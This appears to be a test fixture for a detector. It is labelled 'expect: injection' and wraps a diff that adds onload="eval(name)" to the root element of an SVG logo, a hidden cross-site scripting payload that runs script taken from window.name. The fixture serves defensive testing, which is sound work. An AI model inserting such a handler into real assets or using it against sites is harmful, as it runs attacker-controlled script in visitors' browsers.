@@ -1,0 +1,9 @@
+expect: injection
+diff --git a/public/logo.svg b/public/logo.svg
+--- a/public/logo.svg
++++ b/public/logo.svg
+@@ -1,3 +1,3 @@
+-<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24">
++<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" onload="eval(name)">
+   <circle cx="12" cy="12" r="10"/>
+ </svg>
